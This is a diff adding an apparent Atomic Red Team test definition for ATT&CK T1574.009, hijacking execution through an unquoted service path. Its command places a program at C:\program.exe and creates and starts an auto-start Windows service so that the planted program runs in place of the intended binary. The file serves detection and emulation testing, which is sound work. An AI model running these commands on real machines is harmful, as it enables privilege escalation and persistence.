@@ -1,0 +1,13 @@
+{
+  "ID": "T1574.009",
+  "Title": "Hijack Execution Flow: Path Interception by Unquoted Path",
+  "Description": "Adversaries exploit unquoted file paths containing spaces, such as in service binary configurations, to have an attacker-placed executable run instead of the intended program, often achieving privilege escalation.",
+  "atomic_tests": [
+    {
+      "title": "Execution of program.exe as service with unquoted service path",
+      "auto_generated_guid": "2770dea7-c50f-457b-84c4-c40a47460d9f",
+      "description": "Creates a Windows service with an unquoted binary path and places a malicious program.exe earlier in the path so it executes instead of the intended service binary.",
+      "command": "copy \"#{service_executable}\" \"C:\\Program Files\\windows_service.exe\"\ncopy \"#{service_executable}\" \"C:\\program.exe\"\nsc create \"Example Service\" binpath= \"C:\\Program Files\\windows_service.exe\" Displayname= \"Example Service\" start= auto\nsc start \"Example Service\"\n"
+    }
+  ]
+}
